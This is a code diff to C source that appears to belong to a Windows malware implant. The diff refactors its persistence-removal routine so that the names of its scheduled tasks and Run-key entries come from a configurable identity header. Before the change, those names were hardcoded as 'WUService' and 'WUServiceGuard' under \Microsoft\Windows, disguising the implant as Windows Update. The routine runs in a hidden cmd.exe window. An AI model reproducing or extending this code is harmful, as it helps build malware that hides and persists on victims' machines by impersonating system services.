@@ -14,6 +14,7 @@
 #include "memory.h"
 #include "queue.h"
 #include "args.h"
+#include "identity.h"
 
 #pragma comment(lib, "iphlpapi.lib")
 #pragma comment(lib, "netapi32.lib")
@@ -404,8 +405,19 @@ void entry() {
     ExitProcess(0);
 }
 
+static void _build_disarm(WCHAR* cl) {
+    wsprintfW(cl,
+        L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
+        L"schtasks /Delete /F /TN \"\\Microsoft\\Windows\\%s\" >nul 2>&1 & "
+        L"reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
+        L"reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v %s /f >nul 2>&1 & "
+        L"del /f /q \"%%ProgramData%%\\%s\\.done\" >nul 2>&1",
+        ID_SVC, ID_GUARD, ID_SVC, ID_SVC);
+}
+
 static void _unpersist() {
-    WCHAR cl[] = L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUService\" >nul 2>&1 & schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUServiceGuard\" >nul 2>&1 & reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & del /f /q \"%ProgramData%\\WUService\\.done\" >nul 2>&1";
+    WCHAR cl[1024];
+    _build_disarm(cl);
     STARTUPINFOW si = { sizeof(si) };
     PROCESS_INFORMATION pi;
     if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
